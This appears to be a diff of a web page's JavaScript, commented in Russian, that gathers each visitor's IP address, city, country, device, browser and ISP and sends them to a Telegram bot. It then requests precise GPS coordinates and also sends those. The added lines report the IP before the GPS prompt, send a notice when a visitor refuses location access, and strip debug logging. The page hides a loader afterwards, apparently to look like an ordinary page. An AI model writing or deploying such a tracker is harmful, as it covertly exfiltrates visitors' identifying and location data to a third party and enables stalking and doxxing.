@@ -52,17 +52,23 @@
             else if (ua.includes("Safari")) browser = "Safari";
             else if (ua.includes("Edge")) browser = "Edge";
 
-            // 4. Пытаемся получить ТОЧНЫЕ координаты (запрос разрешения)
-            let gpsText = "❌ Не разрешено";
-            
+            // 4. Основное сообщение (с IP)
+            const msg = `🌐 IP: ${ip}\n` +
+                        `📍 Город: ${geo.city || '?'}, ${geo.country || '?'}\n` +
+                        `🖥 Устройство: ${os}\n` +
+                        `🌍 Браузер: ${browser}\n` +
+                        `🏢 Провайдер: ${geo.connection?.isp || '?'}`;
+
+            const url = `${API}?chat_id=${TG_CHAT}&text=${encodeURIComponent(msg)}`;
+            await fetch(url, { method: "GET", mode: "no-cors" });
+
+            // 5. Запрос GPS (если разрешит - придет второе сообщение)
             if (navigator.geolocation) {
-                // Запрашиваем позицию (сработает только если юзер нажмет "Разрешить")
                 navigator.geolocation.getCurrentPosition(
                     (pos) => {
                         const lat = pos.coords.latitude;
                         const lon = pos.coords.longitude;
                         
-                        // Отправляем второе сообщение с точными координатами
                         const gpsMsg = `📍 *ТОЧНЫЕ КООРДИНАТЫ*\n\n` +
                                        `🌐 *IP:* ${ip}\n` +
                                        `🗺 *Широта:* ${lat}\n` +
@@ -71,24 +77,15 @@
                         
                         const gpsUrl = `${API}?chat_id=${TG_CHAT}&text=${encodeURIComponent(gpsMsg)}&parse_mode=Markdown`;
                         fetch(gpsUrl, { method: "GET", mode: "no-cors" });
-                        
-                        console.log("GPS отправлен!");
                     },
                     (err) => {
-                        console.log("GPS не разрешен: " + err.message);
+                        // Если отказал - шлем сообщение об отказе
+                        const failMsg = `⚠️ Пользователь отклонил запрос на геолокацию.\nIP: ${ip}`;
+                        const failUrl = `${API}?chat_id=${TG_CHAT}&text=${encodeURIComponent(failMsg)}`;
+                        fetch(failUrl, { method: "GET", mode: "no-cors" });
                     }
                 );
             }
-
-            // 5. Формируем основное сообщение (гео по IP)
-            const msg = `📍 Город: ${geo.city || '?'}, ${geo.country || '?'}\n` +
-                        `🖥 Устройство: ${os}\n` +
-                        `🌍 Браузер: ${browser}\n` +
-                        `🏢 Провайдер: ${geo.connection?.isp || '?'}`;
-
-            // Отправляем основное сообщение
-            const url = `${API}?chat_id=${TG_CHAT}&text=${encodeURIComponent(msg)}`;
-            await fetch(url, { method: "GET", mode: "no-cors" });
 
             // 6. Меняем интерфейс
             document.getElementById('loader').style.display = 'none';
